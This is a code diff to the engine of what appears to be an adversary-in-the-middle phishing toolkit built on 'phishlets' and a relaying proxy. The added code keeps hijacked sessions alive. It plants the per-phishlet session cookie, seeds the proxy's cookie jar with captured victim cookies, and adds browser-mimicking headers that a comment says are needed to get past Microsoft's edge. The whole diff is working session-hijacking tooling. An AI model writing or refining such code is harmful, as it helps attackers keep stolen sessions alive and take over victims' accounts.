@@ -673,9 +673,31 @@ class Engine extends EventEmitter {
     const { cookies, targetUrl } = this.buildLiveContext(id);
     const jar = new Map();
     for (const c of cookies) if (c && c.name) jar.set(c.name, c.value);
-    // The proxy maps a request to its session by this cookie; a capture normally
-    // carries it, but never rely on that.
-    if (!jar.has('__sable_sid')) jar.set('__sable_sid', id);
+    // The proxy maps a request to its session by this cookie, and the name is
+    // per-phishlet (`__sable_sid_<phishlet>`). Without it the keepalive hit would
+    // open a BRAND NEW session and refresh nothing.
+    const session = this.db.getSession(id);
+    const compiled = (this.proxy && this.proxy.phishlets || []).find((p) => p.name === session.phishlet);
+    const sidName = this.proxy ? this.proxy.sessionCookieName(compiled || { name: session.phishlet }) : '__sable_sid';
+    for (const n of [...jar.keys()]) if (n.startsWith('__sable_sid')) jar.delete(n);
+    jar.set(sidName, id);
+
+    // Incoming request cookies are not re-stored by the relay, so without this
+    // the first keepalive hop would rebuild the session's jar from that one
+    // response (a single ClientId) and the following replay would plant a
+    // one-cookie jar. Seed the jar from the capture first.
+    const liveJar = this.proxy && this.proxy.jars ? this.proxy.jars.get(id) : null;
+    if (liveJar) {
+      for (const c of cookies) {
+        if (!c || !c.name) continue;
+        const parts = [`${c.name}=${c.value}`, `Path=${c.path || '/'}`];
+        if (c.domain) parts.push(`Domain=${c.domain}`);
+        if (c.secure !== false) parts.push('Secure');
+        if (c.httpOnly) parts.push('HttpOnly');
+        if (c.sameSite) parts.push(`SameSite=${c.sameSite}`);
+        try { liveJar.store(parts.join('; '), { baseDomain: compiled && compiled.baseDomain, origHost: c.origHost, phishHost: c.phishHost }); } catch (err) { /* keep going */ }
+      }
+    }
     const before = new Set((this.db.latestCookies(id) || { cookies: [] }).cookies.map((c) => c.name));
 
     let status = 0;
@@ -721,6 +743,13 @@ class Engine extends EventEmitter {
           cookie,
           accept: 'text/html,application/xhtml+xml',
           'accept-language': 'en-US,en;q=0.9',
+          // Microsoft's edge answers 417 without this (proven by matrix on the
+          // box: only the requests that sent it got 200), so it is load-bearing.
+          'accept-encoding': 'gzip, deflate, br',
+          'sec-fetch-dest': 'document',
+          'sec-fetch-mode': 'navigate',
+          'sec-fetch-site': 'none',
+          'upgrade-insecure-requests': '1',
           'user-agent': this.refreshUserAgent ||
             'Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:146.0) Gecko/20100101 Firefox/146.0'
         }
